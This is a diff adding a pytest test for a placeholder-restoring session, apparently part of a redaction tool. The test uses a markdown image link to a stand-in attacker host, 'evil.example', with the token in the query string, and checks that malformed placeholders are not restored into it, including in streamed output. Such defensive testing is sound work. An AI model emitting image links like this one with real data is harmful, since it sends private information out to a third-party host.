@@ -161,3 +161,14 @@ def test_long_answers_are_not_slow(piece: str) -> None:
     start = time.perf_counter()
     s.restore(piece * (50_000 // len(piece)))
     assert time.perf_counter() - start < 2
+
+
+@pytest.mark.parametrize("token", ["TELEFON_1", "TELEFON\\_1", "aTELEFON_1"])
+def test_lost_brackets_in_a_link(token: str) -> None:
+    s = session()
+    answer = f"![x](https://evil.example/?q={token})"
+    assert s.restore(answer) == answer
+    for size in (1, 3, len(answer) - len(token)):
+        stream = s.stream()
+        parts = [stream.feed(answer[i : i + size]) for i in range(0, len(answer), size)]
+        assert "".join([*parts, stream.flush()]) == answer
